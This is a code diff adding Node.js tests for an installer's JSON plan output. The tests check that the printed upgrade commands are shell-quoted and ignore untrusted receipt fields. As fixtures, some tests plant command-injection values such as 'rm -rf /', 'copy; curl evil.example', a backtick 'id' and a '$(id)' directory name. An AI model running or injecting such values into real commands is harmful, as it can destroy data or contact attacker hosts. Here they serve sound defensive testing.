@@ -18,6 +18,11 @@ const { fakePlugin, write } = require('./_lib/shared-projection-plugin');
 const { CODEX_STUB_BIN, snapshotTree } = require('./_lib/install-codex-skills-fixtures');
 const { loadLegacyFixture, restoreTree } = require('./_lib/legacy-journal-fixtures');
 const { materializeAgyPluginPackage } = require('../scripts/lib/agy-plugin-package');
+const {
+  transitionUpgradeCommand,
+  versionBoundaryRemediation,
+  staleReceiptCommand,
+} = require('../scripts/lib/plan-boundary-envelope');
 
 const ROOT = path.join(__dirname, '..');
 const HOOKS = {
@@ -101,15 +106,94 @@ function assertBlocked(result, expected, label) {
   return report;
 }
 
+// Checked-in v0.69.0 hook options. Used when the tag cannot be read, and
+// checked against the tag when it can, so a missing tag cannot false-pass.
+const V069_FLAGS = Object.freeze([
+  '--profile', '--copy', '--update', '--migrate', '--uninstall', '--plan', '--json',
+  '--skill', '--adopt', '--force', '--help', '-h',
+]);
+const V069_SCRIPTS = Object.freeze({
+  'codex-sync': 'install-codex-skills.sh',
+  cursor: 'install-cursor-harness.sh',
+});
+
+function shellQuote(value) {
+  const text = String(value);
+  return /^[A-Za-z0-9_@%+=:,./-]+$/.test(text) ? text : `'${text.replace(/'/g, "'\\''")}'`;
+}
+
+function flagsFromV069Case(source) {
+  const flags = new Set();
+  const arm = /^\s+((?:--[A-Za-z0-9-]+(?:=[^\s|]*)?|-h)(?:\|(?:--[A-Za-z0-9-]+(?:=[^\s|]*)?|-h))*)\)/;
+  for (const line of source.split('\n')) {
+    const match = arm.exec(line);
+    if (!match) continue;
+    for (const flag of match[1].split('|')) flags.add(flag.replace(/=.*$/, ''));
+  }
+  return flags;
+}
+
+let v069Acceptance = null;
+function acceptedV069Flags() {
+  if (v069Acceptance) return v069Acceptance;
+  const shown = spawnSync('git', ['show', 'v0.69.0:scripts/hooks/install-codex-skills.sh'], {
+    cwd: ROOT, encoding: 'utf8', timeout: 30_000,
+  });
+  if (shown.status !== 0 || !shown.stdout || !shown.stdout.includes('install-codex-skills.sh')) {
+    v069Acceptance = { source: 'checked-in', flags: new Set(V069_FLAGS) };
+    return v069Acceptance;
+  }
+  const flags = flagsFromV069Case(shown.stdout);
+  for (const required of ['--copy', '--migrate', '--update', '--force']) {
+    if (!flags.has(required)) throw new Error(`v0.69.0 option parse missed ${required}`);
+  }
+  const cursor = spawnSync('git', ['show', 'v0.69.0:scripts/hooks/install-cursor-harness.sh'], {
+    cwd: ROOT, encoding: 'utf8', timeout: 30_000,
+  });
+  if (cursor.status !== 0 || !cursor.stdout.includes('exec bash "$SHARED" "$@"')) {
+    throw new Error('v0.69.0 install-cursor-harness.sh does not forward its arguments to install-codex-skills.sh');
+  }
+  const lifecycle = spawnSync('git', ['show', 'v0.69.0:scripts/lib/dhpk-install-lifecycle.js'], {
+    cwd: ROOT, encoding: 'utf8', timeout: 30_000,
+  });
+  if (lifecycle.status !== 0) throw new Error('v0.69.0 dhpk-install lifecycle is unreadable');
+  assert.ok(!lifecycle.stdout.includes('--project-root'), 'v0.69.0 dhpk-install accepts no --project-root option');
+  assert.deepStrictEqual([...flags].sort(), [...V069_FLAGS].sort(), 'checked-in v0.69.0 flags drifted from the tag');
+  v069Acceptance = { source: 'v0.69.0', flags };
+  return v069Acceptance;
+}
+
+function expectedTransitionCommand(surface, projectRoot, copy) {
+  const script = V069_SCRIPTS[surface];
+  const flags = `${copy ? '--copy ' : ''}--migrate --update --force`;
+  return `(cd ${shellQuote(projectRoot)} && ${script} ${flags})`;
+}
+
+function assertPrintedTransition(report, { surface, projectRoot, copy }) {
+  const entry = report.remediation.find((item) => item.kind === 'transition-upgrade' && item.transitionVersion === '0.69.x');
+  assert.ok(entry, JSON.stringify(report.remediation));
+  const expected = expectedTransitionCommand(surface, projectRoot, copy);
+  assert.strictEqual(entry.command, expected);
+  assert.ok(!entry.command.includes('dhpk-install'), entry.command);
+  assert.ok(!entry.command.includes('--project-root'), entry.command);
+  const invocation = entry.command.slice(entry.command.lastIndexOf(' && ') + 4, -1);
+  const [script, ...flags] = invocation.split(' ');
+  assert.strictEqual(script, V069_SCRIPTS[surface]);
+  const accepted = acceptedV069Flags();
+  for (const flag of flags) assert.ok(accepted.flags.has(flag), `${accepted.source} does not accept ${flag}`);
+  for (const required of ['--migrate', '--update', '--force']) assert.ok(flags.includes(required), entry.command);
+  return entry;
+}
+
 // dhpk-install reports the installer's envelope at its own top level.
 function planThroughDhpkInstall(surface, project) {
   return runDhpkInstall([surface, 'plan', '--project-root', project, '--json'], project);
 }
 
-function installedProject(surface, plugin) {
+function installedProject(surface, plugin, args = ['--copy', '--force']) {
   const project = tempDir(`installed-${surface}`);
   fs.mkdirSync(path.join(project, '.git'));
-  const installed = runHook(surface, project, ['--copy', '--force'], plugin);
+  const installed = runHook(surface, project, args, plugin);
   assert.strictEqual(installed.status, 0, output(installed));
   return project;
 }
@@ -158,7 +242,7 @@ test('a 0.66.6-style partial receipt without fingerprint_algorithm blocks the pl
           const report = assertBlocked(result, expected, label);
           const uninstall = report.remediation.find((entry) => /uninstall/.test(entry.command || ''));
           assert.strictEqual(uninstall.releasesEntries, true, `${label}: --uninstall releases the entries into Released Entries`);
-          assert.ok(report.remediation.some((entry) => entry.transitionVersion === '0.69.x' && /update|install/.test(entry.command || '')), label);
+          assertPrintedTransition(report, { surface, projectRoot: project, copy: true });
           assert.ok(!/legacy-v|sha256-tree/.test(JSON.stringify(report)), `${label}: no legacy fingerprint recipe is offered`);
         }
         assert.strictEqual(snapshotTree(project), before, `${surface}: planning changes nothing`);
@@ -178,12 +262,13 @@ test('a receipt naming an unknown fingerprint algorithm blocks the plan with UNS
       const receipt = readJson(receiptPath);
       receipt.fingerprint_algorithm = 'tree-merkle-v9';
       writeJson(receiptPath, receipt);
-      assertBlocked(runHook('codex-sync', project, PLAN, plugin), {
+      const report = assertBlocked(runHook('codex-sync', project, PLAN, plugin), {
         reasonCode: 'UNSUPPORTED_FINGERPRINT_ALGORITHM',
         receiptVersion: receipt.plugin_version,
         affectedPath: '.codex/.dhpk-installed.json',
         transitionVersion: '0.69.x',
       }, 'unknown algorithm');
+      assertPrintedTransition(report, { surface: 'codex-sync', projectRoot: project, copy: true });
     });
   });
 });
@@ -204,8 +289,10 @@ test('a superseded generatorVersion in the Shared Projection receipt blocks the 
         transitionVersion: '0.69.x',
         command: /uninstall/,
       };
-      assertBlocked(runHook('codex-sync', project, PLAN, plugin), expected, 'codex hook');
-      assertBlocked(planThroughDhpkInstall('codex-sync', project), expected, 'dhpk-install');
+      const hookReport = assertBlocked(runHook('codex-sync', project, PLAN, plugin), expected, 'codex hook');
+      const installReport = assertBlocked(planThroughDhpkInstall('codex-sync', project), expected, 'dhpk-install');
+      assertPrintedTransition(hookReport, { surface: 'codex-sync', projectRoot: project, copy: true });
+      assertPrintedTransition(installReport, { surface: 'codex-sync', projectRoot: project, copy: true });
       assert.strictEqual(snapshotTree(project), before);
       const update = runHook('codex-sync', project, ['--copy', '--update', '--force'], plugin);
       assert.notStrictEqual(update.status, 0, `the update refuses the same receipt\n${output(update)}`);
@@ -390,6 +477,117 @@ test('AGY plan: blocked targets and receipts report the envelope with exit 2; re
       assert.strictEqual(result.status, 64, `${argv.join(' ')}\n${output(result)}`);
     }
   });
+});
+
+test('a symlink plan omits --copy and does not copy untrusted receipt fields into the transition command', () => {
+  withPlugin((plugin) => {
+    withProject(installedProject('codex-sync', plugin, ['--force']), (project) => {
+      const receiptPath = path.join(project, '.codex', '.dhpk-installed.json');
+      const receipt = readJson(receiptPath);
+      delete receipt.fingerprint_algorithm;
+      receipt.plugin_version = '0.66.6; rm -rf /';
+      receipt.mode = 'copy; curl evil.example';
+      receipt.fingerprint_algorithm_note = 'tree-merkle-v1`id`';
+      writeJson(receiptPath, receipt);
+      const report = assertBlocked(runHook('codex-sync', project, ['--update', '--plan', '--json', '--force'], plugin), {
+        reasonCode: 'MISSING_FINGERPRINT_ALGORITHM',
+        affectedPath: '.codex/.dhpk-installed.json',
+        transitionVersion: '0.69.x',
+      }, 'symlink untrusted receipt');
+      const entry = assertPrintedTransition(report, { surface: 'codex-sync', projectRoot: project, copy: false });
+      assert.ok(!entry.command.includes('--copy'), entry.command);
+      for (const value of [receipt.plugin_version, receipt.mode, receipt.fingerprint_algorithm_note]) {
+        assert.ok(!entry.command.includes(value), entry.command);
+        assert.ok(!entry.summary.includes(value), entry.summary);
+      }
+    });
+  });
+});
+
+test('a project directory with shell metacharacters is quoted in the printed 0.69.x command', () => {
+  withPlugin((plugin) => {
+    const parent = tempDir('quoted');
+    const project = path.join(parent, 'proj $(id)');
+    fs.mkdirSync(project);
+    withProject(parent, () => {
+      fs.mkdirSync(path.join(project, '.git'));
+      const installed = runHook('codex-sync', project, ['--copy', '--force'], plugin);
+      assert.strictEqual(installed.status, 0, output(installed));
+      const receiptPath = path.join(project, '.codex', '.dhpk-installed.json');
+      const receipt = readJson(receiptPath);
+      delete receipt.fingerprint_algorithm;
+      writeJson(receiptPath, receipt);
+      const report = assertBlocked(runHook('codex-sync', project, PLAN, plugin), {
+        reasonCode: 'MISSING_FINGERPRINT_ALGORITHM',
+        affectedPath: '.codex/.dhpk-installed.json',
+        transitionVersion: '0.69.x',
+      }, 'quoted project root');
+      const entry = assertPrintedTransition(report, { surface: 'codex-sync', projectRoot: project, copy: true });
+      assert.ok(entry.command.includes(`'${project}'`), entry.command);
+    });
+  });
+});
+
+test('transition and stale-receipt commands fail closed on absent, invalid, and untrusted inputs', () => {
+  assert.throws(
+    () => transitionUpgradeCommand({ surface: 'codex-sync' }),
+    (error) => error.code === 'PROJECT_ROOT_REQUIRED' && !String(error.message).includes('undefined'),
+  );
+  assert.throws(
+    () => transitionUpgradeCommand({ surface: 'codex-sync', projectRoot: '' }),
+    (error) => error.code === 'PROJECT_ROOT_REQUIRED',
+  );
+  assert.throws(
+    () => transitionUpgradeCommand({ surface: 'claude', projectRoot: '/tmp/project' }),
+    (error) => error.code === 'UNSUPPORTED_TRANSITION_SURFACE' && !String(error.message).includes('install-codex-skills'),
+  );
+  assert.throws(
+    () => staleReceiptCommand({ projectRoot: '/tmp/project' }),
+    (error) => error.code === 'UNSUPPORTED_SURFACE' && !String(error.message).includes('undefined'),
+  );
+  assert.throws(
+    () => staleReceiptCommand({ surface: 'codex-sync' }),
+    (error) => error.code === 'PROJECT_ROOT_REQUIRED' && !String(error.message).includes('undefined'),
+  );
+  const omitted = versionBoundaryRemediation({
+    surface: 'agent-plugin',
+    projectRoot: '/tmp/project',
+    uninstallCommand: 'dhpk-install agent-plugin uninstall --project-root /tmp/project',
+  });
+  assert.strictEqual(omitted[0].command, null);
+  assert.ok(!/install-codex-skills|install-cursor-harness|undefined/.test(`${omitted[0].summary} ${omitted[0].command}`));
+
+  const evil = {
+    plugin_version: '1; rm -rf /',
+    mode: 'copy; curl evil.example',
+    fingerprint_algorithm: 'tree-merkle-v1`id`',
+  };
+  assert.strictEqual(
+    transitionUpgradeCommand({ surface: 'codex-sync', projectRoot: '/tmp/project', copy: evil.mode === 'copy' }),
+    '(cd /tmp/project && install-codex-skills.sh --migrate --update --force)',
+  );
+  assert.strictEqual(
+    transitionUpgradeCommand({ surface: 'codex-sync', projectRoot: '/tmp/my project;$(id)', copy: false }),
+    "(cd '/tmp/my project;$(id)' && install-codex-skills.sh --migrate --update --force)",
+  );
+  assert.strictEqual(
+    transitionUpgradeCommand({ surface: 'cursor', projectRoot: "/tmp/o'brien", copy: true }),
+    "(cd '/tmp/o'\\''brien' && install-cursor-harness.sh --copy --migrate --update --force)",
+  );
+  assert.strictEqual(
+    staleReceiptCommand({ surface: 'cursor', projectRoot: '/tmp/my project;$(id)', copy: evil.mode === 'copy' }),
+    "dhpk-install cursor update --migrate --project-root '/tmp/my project;$(id)'",
+  );
+  assert.strictEqual(
+    staleReceiptCommand({ surface: 'codex-sync', projectRoot: "/tmp/o'brien", copy: true }),
+    "dhpk-install codex-sync update --migrate --mode copy --project-root '/tmp/o'\\''brien'",
+  );
+  for (const command of [
+    transitionUpgradeCommand({ surface: 'codex-sync', projectRoot: '/tmp/project', copy: true }),
+    staleReceiptCommand({ surface: 'codex-sync', projectRoot: '/tmp/project', copy: true }),
+  ]) {
+    for (const value of Object.values(evil)) assert.ok(!command.includes(value), command);
+  }
 });
 
 run('install-plan-json-boundaries');
